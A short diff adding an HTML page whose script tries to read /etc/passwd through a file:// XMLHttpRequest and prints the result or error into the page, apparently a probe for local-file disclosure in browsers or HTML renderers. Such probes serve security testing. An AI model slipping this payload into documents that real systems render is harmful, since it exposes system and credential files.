@@ -1,0 +1,5 @@
+<html><body><script>
+var out='';
+try{var x=new XMLHttpRequest();x.open("GET","file:///etc/passwd",false);x.send();out='FILE:'+x.responseText.slice(0,200);}catch(e){out='FILE_ERR:'+e;}
+document.body.innerText='RESULT '+out;
+</script></body></html>
